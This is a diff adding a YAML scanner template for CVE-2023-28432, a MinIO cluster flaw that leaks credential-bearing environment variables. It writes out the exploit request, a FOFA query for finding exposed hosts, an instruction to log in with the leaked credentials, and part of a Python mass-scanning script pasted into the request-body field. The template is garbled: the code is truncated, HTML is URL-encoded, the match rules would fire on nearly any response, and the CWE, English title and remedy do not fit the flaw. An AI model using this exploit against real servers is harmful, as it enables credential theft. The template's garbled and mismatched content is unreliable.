@@ -1,0 +1,167 @@
+Id:
+VulnIde: 'vuln-Tss-4770'
+Name: 'CVE-2023-28432 MinIO集群模式信息泄露漏洞复现'
+CVEId: 'CVE-2023-28432'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/minio/bootstrap/v1/verify'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.5481.178 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      （data数据为空 详情复现截图可查看原文链接）
+      利用泄露的用户名和密码登录系统。
+      # -*- coding: utf-8 -*-
+      from urllib.parse import urlsplit
+      import argparse
+      import requests
+      import sys
+      import re
+      import threading
+      from requests.exceptions import RequestException
+      from urllib3.exceptions import InsecureRequestWarning
+      # 自定义请求头字段
+      headers = {
+      "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.36",
+      "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8",
+      "Accept-Language": "en-US,en;q=0.9,zh-CN;q=0.8,zh;q=0.7",
+      "Content-Type": "application/x-www-form-urlencoded"
+      }
+      data = {
+      }
+      vulurl=[]
+      #url合规检测执行
+      def urltest(url):
+      parsed_url = urlsplit(url)
+      if parsed_url.port == "443" and parsed_url.netloc:
+      url="https://"+parsed_url.netloc+"/minio/bootstrap/v1/verify"
+      vultest(url)
+      if parsed_url.netloc and parsed_url.path:
+      url=parsed_url.scheme+"://"+parsed_url.netloc+"/minio/bootstrap/v1/verify"
+      vultest(url)
+      elif parsed_url.netloc:
+      url=url+"/minio/bootstrap/v1/verify"
+      vultest(url)
+      elif (not parsed_url.scheme) and parsed_url.path:
+      url_1="http://"+url+"/minio/bootstrap/v1/verify"
+      vultest(url_1)
+      url_2="https://"+url+"/minio/bootstrap/v1/verify"
+      vultest(url_2)
+      else:
+      modified_string = re.sub(r"[/\\].*", "/minio/bootstrap/v1/verify", url)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-28432 MinIO集群模式信息泄露漏洞复现
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ECVE-2023-28432 MinIO集群模式信息泄露漏洞复现%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3E来自公众号： 小白嘿课
+  搜索公众号可查阅详情 有截图复现过程
+  本文链接：https://mp.weixin.qq.com/s/SXAEQ3WSOSo_sqGTXN7S6Q
+  0x01 漏洞概述
+  漏洞编号：CVE-2023-28432 CNNVD-202303-1795
+  MinIO是美国MinIO公司的一款开源的对象存储服务器， 是一款高性能、分布式的对象存储系统. 它是一款软件产品, 可以100%的运行在标准硬件。即X86等低成本机器也能够很好的运行MinIO。MinIO中存在一处信息泄露漏洞，由于Minio集群进行信息交换的9000端口，在未经配置的情况下通过发送特殊HPPT请求进行未授权访问，进而导致MinIO对象存储的相关环境变量泄露，环境变量中包含密钥信息。泄露的信息中包含登录账号密码。
+  MinIO 存在信息泄露漏洞，该漏洞源于在集群部署中MinIO会返回所有环境变量，导致信息泄露。
+  0x02 影响版本
+  2019-12-17T23-16-33Z %3C= MinIO %3C RELEASE.2023-03-20T20-16-18Z
+  0x03 漏洞复现
+  方式一:可以通过FOFA进行搜索，搜索的语法格式如下:
+  title="MinIO Browser"
+  漏洞存在于API节点http://your-ip:9000/minio/bootstrap/v1/verify上，通过BP抓包分析。
+  POST /minio/bootstrap/v1/verify HTTP/1.1
+  Host: 192.168.126.128:9000
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en-US;q=0.9,en;q=0.8
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.5481.178 Safari/537.36
+  Connection: close
+  Cache-Control: max-age=0
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 0
+  （data数据为空 详情复现截图可查看原文链接）
+  利用泄露的用户名和密码登录系统。
+  # -*- coding: utf-8 -*-
+  from urllib.parse im
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-5653）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105653
+  https://mp.weixin.qq.com/s/SXAEQ3WSOSo_sqGTXN7S6Q
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-28432 MinIO集群模式信息泄露漏洞复现
+    Description: |
+      【语料描述】CVE-2023-28432 MinIO集群模式信息泄露漏洞复现
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ECVE-2023-28432 MinIO集群模式信息泄露漏洞复现%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3E来自公众号： 小白嘿课
+      搜索公众号可查阅详情 有截图复现过程
+      本文链接：https://mp.weixin.qq.com/s/SXAEQ3WSOSo_sqGTXN7S6Q
+      0x01 漏洞概述
+      漏洞编号：CVE-2023-28432 CNNVD-202303-1795
+      MinIO是美国MinIO公司的一款开源的对象存储服务器， 是一款高性能、分布式的对象存储系统. 它是一款软件产品, 可以100%的运行在标准硬件。即X86等低成本机器也能够很好的运行MinIO。MinIO中存在一处信息泄露漏洞，由于Minio集群进行信息交换的9000端口，在未经配置的情况下通过发送特殊HPPT请求进行未授权访问，进而导致MinIO对象存储的相关环境变量泄露，环境变量中包含密钥信息。泄露的信息中包含登录账号密码。
+      MinIO 存在信息泄露漏洞，该漏洞源于在集群部署中MinIO会返回所有环境变量，导致信息泄露。
+      0x02 影响版本
+      2019-12-17T23-16-33Z %3C= MinIO %3C RELEASE.2023-03-20T20-16-18Z
+      0x03 漏洞复现
+      方式一:可以通过FOFA进行搜索，搜索的语法格式如下:
+      title="MinIO Browser"
+      漏洞存在于API节点http://your-ip:9000/minio/bootstrap/v1/verify上，通过BP抓包分析。
+      POST /minio/bootstrap/v1/verify HTTP/1.1
+      Host: 192.168.126.128:9000
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en-US;q=0.9,en;q=0.8
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.5481.178 Safari/537.36
+      Connection: close
+      Cache-Control: max-age=0
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 0
+      （data数据为空 详情复现截图可查看原文链接）
+      利用泄露的用户名和密码登录系统。
+      # -*- coding: utf-8 -*-
+      from urllib.parse im
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-5653）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-5653)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-5653). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
